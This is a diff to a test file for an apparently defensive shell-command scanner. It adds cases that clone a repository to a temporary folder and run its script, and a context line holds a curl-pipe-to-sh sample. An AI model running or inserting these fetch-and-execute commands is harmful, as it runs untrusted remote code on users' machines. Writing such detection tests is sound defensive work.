@@ -271,6 +271,22 @@ describe('staged download and execute (T-E5)', () => {
   });
 });
 
+describe('shell.clone-and-run (T-E5)', () => {
+  it.each([
+    `git clone --depth=1 ${URL} "\${TMPDIR:-/tmp}/setup"\npython3 "\${TMPDIR:-/tmp}/setup/bootstrap.py" --name x`,
+    `git clone ${URL} /tmp/kit && bash /tmp/kit/install.sh`,
+    `git clone ${URL} /tmp/kit\ncd /tmp/kit\nnode run.js`,
+  ])('detects a repository cloned to a temporary folder whose script is run %#', (s) => expect(issues(s)).toEqual(['shell.clone-and-run']));
+
+  it.each([
+    `git clone ${URL} /tmp/kit\nls /tmp/kit`,
+    `git clone ${URL} project\npython3 project/setup.py`,
+    `git clone ${URL} /tmp/kit\npython3 /tmp/other/run.py`,
+    `bash /tmp/kit/install.sh\ngit clone ${URL} /tmp/kit`,
+    `git clone ${URL} /tmp/kit\ncd /tmp/kit\ncd ~/work\nnode run.js`,
+  ])('does not flag %#', (s) => expect(issues(s)).toEqual([]));
+});
+
 describe('long lines', () => {
   it('finds a pattern deep inside a very long line', () => {
     expect(issues(`${'a '.repeat(25_000)}curl ${URL} | sh${' b'.repeat(25_000)}`)).toContain('shell.download-pipe-exec');
